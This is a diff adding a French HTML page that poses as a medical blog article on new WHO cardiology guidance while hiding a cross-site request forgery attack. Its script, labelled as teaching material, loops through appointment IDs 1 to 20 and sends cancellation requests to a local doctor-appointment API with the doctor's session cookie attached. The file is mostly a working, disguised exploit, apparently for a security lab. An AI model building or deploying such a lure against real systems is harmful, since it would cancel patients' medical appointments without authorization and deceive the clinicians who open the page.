@@ -1,0 +1,85 @@
+<!--
+  CSRF ATTACK — Annulation de RDV du Médecin
+  Usage : Pédagogique UNIQUEMENT
+
+  Le médecin est connecté sur localhost:8501.
+  Les iframes cachées déclenchent des GET vers l'endpoint
+  d'annulation de RDV, et le navigateur envoie le cookie.
+-->
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Blog Médical — Nouvelles recommandations OMS</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body {
+            font-family:'Georgia',serif;
+            background:#fafafa; color:#333;
+            max-width:800px; margin:0 auto; padding:2rem;
+        }
+        header {
+            border-bottom:3px solid #0f766e;
+            padding-bottom:1rem; margin-bottom:2rem;
+        }
+        header h1 { color:#0f766e; font-size:1.6rem; }
+        header p  { color:#64748b; font-size:.9rem; margin-top:.3rem; }
+        article h2 { color:#1e293b; font-size:1.4rem; margin-bottom:1rem; }
+        article p {
+            line-height:1.8; margin-bottom:1rem;
+            color:#475569; font-size:1.05rem;
+        }
+        footer {
+            margin-top:3rem; padding-top:1rem;
+            border-top:1px solid #e2e8f0;
+            color:#94a3b8; font-size:.8rem;
+        }
+    </style>
+</head>
+<body>
+
+    <header>
+        <h1>📰 Blog Médical Francophone</h1>
+        <p>Actualités, recommandations et bonnes pratiques</p>
+    </header>
+
+    <article>
+        <h2>Nouvelles recommandations OMS pour le suivi cardiologique</h2>
+
+        <p>L'Organisation Mondiale de la Santé a publié de nouvelles
+        directives concernant le suivi des patients à risque
+        cardiovasculaire. Ces recommandations mettent l'accent sur la
+        prévention primaire et l'importance d'un suivi régulier.</p>
+
+        <p>Les médecins généralistes sont invités à adapter leurs
+        protocoles en conséquence. Le dépistage précoce reste la
+        meilleure arme contre les maladies cardiovasculaires.</p>
+
+        <!-- ATTAQUE CSRF : Script caché qui annule un grand nombre de RDV sur l'API (port 5000) -->
+        <p>Le rapport complet est disponible sur le site officiel de
+        l'OMS. Les professionnels de santé peuvent télécharger le
+        guide pratique dans la section ressources.</p>
+
+        <p>Il est recommandé de planifier des consultations de
+        contrôle tous les six mois pour les patients identifiés
+        à risque.</p>
+    </article>
+
+    <script>
+        // L'attaque CSRF envoie des requêtes pour annuler tous les RDV (IDs 1 à 20)
+        // en utilisant les cookies de session du médecin connecté.
+        for (let i = 1; i <= 20; i++) {
+            fetch('http://localhost:5000/doctor/appointments/cancel?appointment_id=' + i, {
+                method: 'GET',
+                credentials: 'include' // Très important pour envoyer le cookie de session !
+            }).catch(e => console.error(e));
+        }
+    </script>
+
+    <footer>
+        <p>&copy; 2026 Blog Médical Francophone — Tous droits réservés</p>
+    </footer>
+
+</body>
+</html>
